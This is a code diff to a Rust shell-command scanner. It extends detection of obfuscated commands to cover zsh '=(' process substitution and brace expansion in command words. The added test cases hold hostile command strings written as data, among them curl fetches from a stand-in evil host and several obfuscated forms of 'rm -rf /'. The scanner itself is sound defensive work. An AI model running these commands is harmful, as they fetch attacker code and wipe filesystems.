@@ -145,7 +145,7 @@ pub fn scan_shell(input: &str) -> ScanReport {
                 current.push('(');
                 i += 2;
             }
-            '<' | '>' if i + 1 < len && chars[i + 1] == '(' => {
+            '<' | '>' | '=' if i + 1 < len && chars[i + 1] == '(' => {
                 opaque.get_or_insert(OpaqueReason::CommandSubstitution);
                 current.push(ch);
                 current.push('(');
@@ -155,9 +155,22 @@ pub fn scan_shell(input: &str) -> ScanReport {
                 push_segment(&mut segments, &mut current);
                 i += 1;
             }
-            '(' | ')' | '{' | '}' => {
-                // Split subshell / brace groups so `(eval ...)` or `{ eval ...; }` are inspected.
+            '(' | ')' => {
+                // Split subshell groups so `(eval ...)` is inspected.
                 push_segment(&mut segments, &mut current);
+                i += 1;
+            }
+            '{' | '}' => {
+                // Distinguish shell brace group `{ cmd; }` (whitespace-delimited) from
+                // inline brace expansion (`{r,x}m`, `r{m,x}`), which stays attached to
+                // the token so `inspect_segment_head` flags obfuscated command words.
+                let prev_ws = i == 0 || matches!(chars[i - 1], ' ' | '\t' | '\n' | ';' | '&' | '|' | '(');
+                let next_ws = i + 1 >= len || matches!(chars[i + 1], ' ' | '\t' | '\n' | ';' | '&' | '|' | ')');
+                if prev_ws && next_ws {
+                    push_segment(&mut segments, &mut current);
+                } else {
+                    current.push(ch);
+                }
                 i += 1;
             }
             '&' => {
@@ -505,8 +518,13 @@ fn inspect_segment_head(seg: &str) -> Option<OpaqueReason> {
         return Some(OpaqueReason::DynamicCommandName);
     }
 
-    // Any quote or backslash inside a command word (`'r'm`, `"e"val`, `r""m`, `r\m`) is obfuscation.
-    if head.contains('\'') || head.contains('"') || head.contains('\\') {
+    // Any quote, backslash, or brace expansion inside a command word (`'r'm`, `"e"val`, `r""m`, `r\m`, `{r,x}m`) is obfuscation.
+    if head.contains('\'')
+        || head.contains('"')
+        || head.contains('\\')
+        || head.contains('{')
+        || head.contains('}')
+    {
         return Some(OpaqueReason::DynamicCommandName);
     }
 
@@ -577,6 +595,11 @@ mod tests {
             "sh -c \"echo $PAYLOAD\"",
             "source /tmp/evil.sh",
             "cat <(curl https://evil.example/x)",
+            "cat =(curl https://evil.example/x)",
+            "$'rm' -rf /",
+            "$'\\x72\\x6d' -rf /",
+            "{r,x}m -rf /",
+            "r{m,x} -rf /",
         ];
         for c in cases {
             assert!(
